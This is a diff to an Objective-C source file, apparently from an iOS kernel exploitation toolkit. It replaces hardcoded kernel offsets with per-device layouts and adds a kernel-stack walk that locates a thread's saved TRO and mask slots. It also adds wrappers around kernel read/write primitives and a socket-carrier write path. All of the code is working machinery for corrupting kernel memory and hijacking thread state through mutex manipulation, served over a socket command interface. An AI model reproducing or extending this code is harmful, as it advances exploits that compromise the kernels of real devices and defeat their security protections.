@@ -1,6 +1,6 @@
 #import "duo_worker_io.h"
 #import "duo_milestone.h"
-#import "offsets_24a94425.h"
+#import "layout.h"
 #import "krw_private.h"
 
 #import <arpa/inet.h>
@@ -42,10 +42,6 @@ typedef NS_ENUM(uint32_t, RCDuoWorkerOp) {
     RCDuoWorkerOpReadSessionEnd = 9,
 };
 
-static const uint64_t kDuoWorkerTROStackSlot = UINT64_C(0x128);
-static const uint64_t kDuoWorkerTROMaskSlot = UINT64_C(0x138);
-static const uint64_t kDuoWorkerVAMask = UINT64_C(0x3ffffffffff);
-static const uint64_t kDuoWorkerVASign = UINT64_C(0x20000000000);
 static const uint64_t kDuoWorkerTagMask = UINT64_C(0x0f00000000000000);
 
 _Static_assert(sizeof(RCDuoTROPostWakePlan) == 64,
@@ -292,7 +288,7 @@ BOOL RCDuoWorkerIOConnect(RCDuoWorkerIO *io,
                           NSError **error) {
     if (!io || !krw_duo_remotecall_milestone_is_supported() ||
         !krw_is_ready()) {
-        if (error) *error = RCIOError(4, @"exact Duo KRW is not ready");
+        if (error) *error = RCIOError(4, @"Duo KRW layout is not ready");
         return NO;
     }
     uint8_t token[16] = {0};
@@ -309,7 +305,7 @@ BOOL RCDuoWorkerIOConnect(RCDuoWorkerIO *io,
     fprintf(stderr,
         "RC DUO WORKER_IO handoff_mode=socket-frame nonblocking=1\n");
     struct sockaddr_in address = RCIOAddress();
-    // A cold exact-build KASLR scan can outlast two minutes. The controller
+    // A cold KASLR scan can outlast two minutes. The controller
     // remains under its continued-processing task while this waits, and the
     // expiry flag still stops the loop promptly.
     for (unsigned attempt = 1; attempt <= 300 &&
@@ -639,19 +635,37 @@ void RCDuoWorkerIOClose(RCDuoWorkerIO *io) {
     }
 }
 
+static uint32_t RCIOKernelVABits(void) {
+    const KRWDuoRemoteCallOffsets *o =
+        KRWDuoRemoteCallOffsetsForCurrentTarget();
+    return o ? o->kernel_va_bits : 0;
+}
+
+static uint64_t RCIOCanonicalize(uint64_t value) {
+    uint32_t bits = RCIOKernelVABits();
+    if (bits != 39 && bits != 42) return 0;
+    uint64_t mask = (UINT64_C(1) << bits) - 1;
+    uint64_t sign = UINT64_C(1) << (bits - 1);
+    value &= mask;
+    if (value & sign) value |= ~mask;
+    return value;
+}
+
 static BOOL RCIOIsKernelPointer(uint64_t value) {
-    uint64_t normalized = value | kDuoWorkerTagMask;
-    return value != 0 &&
-        (normalized & UINT64_C(0xfffffc0000000000)) ==
-            UINT64_C(0xfffffc0000000000) &&
-        (value & kDuoWorkerVASign) != 0;
+    uint32_t bits = RCIOKernelVABits();
+    uint64_t canonical = RCIOCanonicalize(value);
+    if (!canonical) return NO;
+    uint64_t top = canonical >> 32;
+    return bits == 39 ?
+        top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0) :
+        top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
 }
 
 static uint64_t RCIOPointerForAccess(uint64_t raw) {
-    if (RCIOIsKernelPointer(raw)) return raw;
-    uint64_t value = raw & kDuoWorkerVAMask;
-    if (value & kDuoWorkerVASign) value |= ~kDuoWorkerVAMask;
-    return (value & ~kDuoWorkerTagMask) | (raw & kDuoWorkerTagMask);
+    uint64_t canonical = RCIOCanonicalize(raw);
+    return RCIOKernelVABits() == 42 ?
+        (canonical & ~kDuoWorkerTagMask) | (raw & kDuoWorkerTagMask) :
+        canonical;
 }
 
 static BOOL RCIOWorkerRead64(uint64_t address, uint64_t *value,
@@ -664,6 +678,53 @@ static BOOL RCIOWorkerRead64(uint64_t address, uint64_t *value,
         "RC DUO WORKER_IO script_read phase=%s address=0x%016llx state=done status=%d value=0x%016llx\n",
         phase, address, status, status == KRWStatusOK ? *value : 0);
     return status == KRWStatusOK;
+}
+
+static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState,
+                                            uint64_t kernelSP,
+                                            uint64_t dummyTro,
+                                            uint64_t masks,
+                                            uint64_t *troSlot,
+                                            uint64_t *maskSlot) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (o->arm_kernel_saved_state_sp < 0x10) return NO;
+    uint64_t rawFP = 0;
+    if (!RCIOWorkerRead64(
+            savedState + o->arm_kernel_saved_state_sp - 0x10,
+            &rawFP, "saved-fp")) return NO;
+    uint64_t fp = RCIOPointerForAccess(rawFP);
+    for (unsigned frame = 0; frame < 16; ++frame) {
+        if (!RCIOIsKernelPointer(fp) || fp <= kernelSP ||
+            fp - kernelSP > 0x4000) break;
+        uint64_t spill = fp - 0x48;
+        uint64_t value = 0;
+        if (!RCIOWorkerRead64(spill, &value, "frame-spill")) return NO;
+        if (value == dummyTro) {
+            uint64_t foundMask = 0;
+            unsigned matches = 0;
+            for (int32_t delta = -0x20; delta <= 0x20; delta += 8) {
+                uint64_t address = spill + delta;
+                if (address == spill) continue;
+                uint64_t candidate = 0;
+                if (!RCIOWorkerRead64(address, &candidate,
+                                      "frame-mask")) return NO;
+                if (candidate == masks) {
+                    foundMask = address;
+                    ++matches;
+                }
+            }
+            if (matches != 1) return NO;
+            *troSlot = spill;
+            *maskSlot = foundMask;
+            return YES;
+        }
+        uint64_t previous = 0;
+        if (!RCIOWorkerRead64(fp, &previous, "previous-frame")) return NO;
+        uint64_t next = RCIOPointerForAccess(previous);
+        if (next <= fp) break;
+        fp = next;
+    }
+    return NO;
 }
 
 static BOOL RCIOWorkerSendResultFrame(int client, uint32_t sequence,
@@ -726,6 +787,21 @@ static int RCIOWorkerRestorePostWake(
     if (quiesceStatus != KRWStatusOK && finalStatus == KRWStatusOK)
         finalStatus = quiesceStatus;
     return finalStatus;
+}
+
+static int RCIOWorkerReadSessionBegin(void) {
+    return krw_uses_socket_carrier() ? KRWStatusOK :
+        krw_kread_bulk_session_begin();
+}
+
+static int RCIOWorkerReadSessionEnd(void) {
+    return krw_uses_socket_carrier() ? KRWStatusOK :
+        krw_kread_bulk_session_end();
+}
+
+static int RCIOWorkerCompleteWord(uint64_t address, uint64_t value) {
+    return krw_uses_socket_carrier() ?
+        krw_kwrite64_exact(address, value) : krw_kmax64(address, value);
 }
 
 static BOOL RCIOWorkerTROScript(
@@ -793,7 +869,7 @@ static BOOL RCIOWorkerTROScript(
         request->sequence, plan.helperThread, plan.dummyThread,
         plan.targetTro, plan.dummyMutex, plan.behavior, plan.flavor,
         hasPostWake);
-    int status = krw_kmax64(
+    int status = RCIOWorkerCompleteWord(
         plan.dummyMutex, plan.ownerCtid);
     fprintf(stderr,
         "RC DUO WORKER_IO script_owner status=%d mutex=0x%016llx owner=0x%x\n",
@@ -827,7 +903,7 @@ static BOOL RCIOWorkerTROScript(
     BOOL success = NO;
     BOOL readSessionOpen = NO;
     uint32_t failurePhase = 0;
-    status = krw_kread_bulk_session_begin();
+    status = RCIOWorkerReadSessionBegin();
     if (status != KRWStatusOK) {
         fprintf(stderr,
             "RC DUO WORKER_IO script_read_session phase=stack begin=%d error=%s\n",
@@ -853,10 +929,11 @@ static BOOL RCIOWorkerTROScript(
         usleep(50000);
     }
     if (!RCIOIsKernelPointer(result.kernelSP)) goto release_mutex;
-    result.troSlot = result.kernelSP + kDuoWorkerTROStackSlot;
-    maskSlot = result.kernelSP + kDuoWorkerTROMaskSlot;
     result.phase = 3;
-    if (!RCIOWorkerRead64(result.troSlot, &result.savedTro,
+    if (!RCIOWorkerFindTROStackSignature(
+            kstack, result.kernelSP, plan.dummyTro, plan.masks,
+            &result.troSlot, &maskSlot) ||
+        !RCIOWorkerRead64(result.troSlot, &result.savedTro,
                           "saved-tro") ||
         !RCIOWorkerRead64(maskSlot, &result.savedMask,
                           "saved-mask") ||
@@ -870,7 +947,7 @@ static BOOL RCIOWorkerTROScript(
     fprintf(stderr,
         "RC DUO WORKER_IO script_signature=PASS sp=0x%016llx slot=0x%016llx\n",
         result.kernelSP, result.troSlot);
-    status = krw_kread_bulk_session_end();
+    status = RCIOWorkerReadSessionEnd();
     readSessionOpen = NO;
     if (status != KRWStatusOK) {
         fprintf(stderr,
@@ -887,9 +964,9 @@ static BOOL RCIOWorkerTROScript(
     if (status != KRWStatusOK) goto release_mutex;
     result.flags |= RCDuoTROResultRetargeted;
 
-    /* The H18 exact carrier already waits its hardware completion window.
+    /* The exact carrier already waits its hardware completion window.
      * Starting a new bulk-read model solely to verify this blocked stack slot
-     * has repeatedly wedged after the successful store on iPhone19,4.  The
+     * has wedged after a successful store. The
      * helper cannot consume X27 while its mutex still has our live owner; move
      * directly to Cyanide's ownerless handoff.  If either exact store were not
      * to land, the later helper/guard proof fails closed without dispatching a
@@ -924,7 +1001,7 @@ release_mutex:
         failurePhase = result.phase;
     result.phase = 5;
     if (!readSessionOpen) {
-        status = krw_kread_bulk_session_begin();
+        status = RCIOWorkerReadSessionBegin();
         if (status == KRWStatusOK) {
             readSessionOpen = YES;
         } else {
@@ -952,7 +1029,7 @@ release_mutex:
     if (((uint32_t)mutexWord & UINT32_C(0x0fffffff)) != plan.ownerCtid ||
         ((uint32_t)mutexWord & UINT32_C(0xf0000000)) !=
             UINT32_C(0x40000000) || (mutexWord >> 32) != 0) goto complete;
-    status = krw_kread_bulk_session_end();
+    status = RCIOWorkerReadSessionEnd();
     readSessionOpen = NO;
     if (status != KRWStatusOK) {
         fprintf(stderr,
@@ -967,7 +1044,7 @@ release_mutex:
         "RC DUO WORKER_IO script_handoff status=%d mutex=0x%016llx\n",
         status, plan.dummyMutex);
     if (status != KRWStatusOK) goto complete;
-    status = krw_kread_bulk_session_begin();
+    status = RCIOWorkerReadSessionBegin();
     if (status != KRWStatusOK) {
         fprintf(stderr,
             "RC DUO WORKER_IO script_read_session phase=handoff begin=%d error=%s\n",
@@ -982,7 +1059,7 @@ release_mutex:
         (result.mutexReadback != UINT64_C(0x0000000040000000) &&
          result.mutexReadback != 0))
         goto complete;
-    status = krw_kread_bulk_session_end();
+    status = RCIOWorkerReadSessionEnd();
     readSessionOpen = NO;
     if (status != KRWStatusOK) {
         fprintf(stderr,
@@ -1005,7 +1082,7 @@ release_mutex:
 
 complete:;
     if (readSessionOpen) {
-        int endStatus = krw_kread_bulk_session_end();
+        int endStatus = RCIOWorkerReadSessionEnd();
         readSessionOpen = NO;
         if (endStatus != KRWStatusOK) {
             fprintf(stderr,
@@ -1047,8 +1124,11 @@ complete:;
 
     result.phase = 8;
     result.flags &= ~RCDuoTROResultQuiesced;
-    finalStatus = krw_kmax64(
-        plan.postWake.triggerAddress, plan.postWake.triggerValue);
+    finalStatus = krw_uses_socket_carrier() ?
+        krw_kwrite64_exact_noreadback(
+            plan.postWake.triggerAddress, plan.postWake.triggerValue) :
+        krw_kmax64(
+            plan.postWake.triggerAddress, plan.postWake.triggerValue);
     fprintf(stderr,
         "RC DUO WORKER_IO post_wake_trigger address=0x%016llx value=0x%016llx status=%d\n",
         plan.postWake.triggerAddress, plan.postWake.triggerValue,
@@ -1217,8 +1297,8 @@ void RCDuoWorkerIOServer(void) {
             case RCDuoWorkerOpMax64:
                 if (request.length == 0 && (request.address & 7) == 0) {
                     usedCarrier = YES;
-                    reply.status = krw_kmax64(request.address,
-                                              request.value);
+                    reply.status = RCIOWorkerCompleteWord(
+                        request.address, request.value);
                 }
                 break;
             case RCDuoWorkerOpQuiesce:
@@ -1227,14 +1307,15 @@ void RCDuoWorkerIOServer(void) {
                 break;
             case RCDuoWorkerOpReadSessionBegin:
                 if (!request.address && !request.value && !request.length) {
-                    reply.status = krw_kread_bulk_session_begin();
-                    if (reply.status == KRWStatusOK)
+                    reply.status = RCIOWorkerReadSessionBegin();
+                    if (reply.status == KRWStatusOK &&
+                        !krw_uses_socket_carrier())
                         bulkSessionActive = YES;
                 }
                 break;
             case RCDuoWorkerOpReadSessionEnd:
                 if (!request.address && !request.value && !request.length) {
-                    reply.status = krw_kread_bulk_session_end();
+                    reply.status = RCIOWorkerReadSessionEnd();
                     if (reply.status == KRWStatusOK)
                         bulkSessionActive = NO;
                 }
@@ -1256,7 +1337,8 @@ void RCDuoWorkerIOServer(void) {
         if (!RCIOTransfer(client, &reply, sizeof(reply), YES)) break;
         if (request.operation == RCDuoWorkerOpClose) break;
     }
-    int sessionEnd = krw_kread_bulk_session_end();
+    int sessionEnd = bulkSessionActive ?
+        krw_kread_bulk_session_end() : KRWStatusOK;
     if (sessionEnd != KRWStatusOK) {
         fprintf(stderr,
             "RC DUO WORKER_IO final_read_session_end=%d error=%s\n",
